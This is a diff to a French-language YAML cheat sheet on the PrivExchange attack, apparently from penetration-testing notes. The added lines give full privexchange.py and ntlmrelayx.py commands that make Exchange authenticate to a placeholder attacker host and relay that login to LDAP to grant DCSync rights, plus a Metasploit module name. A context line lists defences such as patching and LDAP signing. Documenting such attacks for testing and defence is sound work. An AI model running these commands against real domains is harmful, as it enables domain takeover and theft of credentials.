@@ -34,5 +34,7 @@ sections:
       - "**Parade** : patch, signature LDAP, retirer les droits de réplication aux serveurs Exchange."
   - titre: Outils
     points:
-      - "`privexchange.py -h exchange.domaine.lab -d domaine.lab -u utilisateur -ah hôte-attaquant`"
-      - "`ntlmrelayx.py -t ldap://dc.domaine.lab --escalate-user utilisateur`"
+
+      - "`python3 privexchange.py -ah hote-attaquant.domaine.lab exchange01.domaine.lab -u utilisateur -d domaine.lab` — l'hôte attaquant (`-ah`, obligatoire, en port 80 par défaut) puis le serveur Exchange ; `-hashes` ou `--no-ssl` selon la cible."
+      - "Côté réception : `ntlmrelayx.py -t ldap://dc01.domaine.lab --escalate-user utilisateur --no-dump` — le compte machine d'Exchange est relayé vers LDAP : l'utilisateur rejoint « Exchange Windows Permissions » et obtient DCSync (fiche dédiée)."
+      - "Mécanisme : le service push d'Exchange s'authentifie en NTLM vers `http://hote-attaquant/privexchange/…` ; Metasploit `auxiliary/scanner/http/exchange_web_server_pushsubscription`."
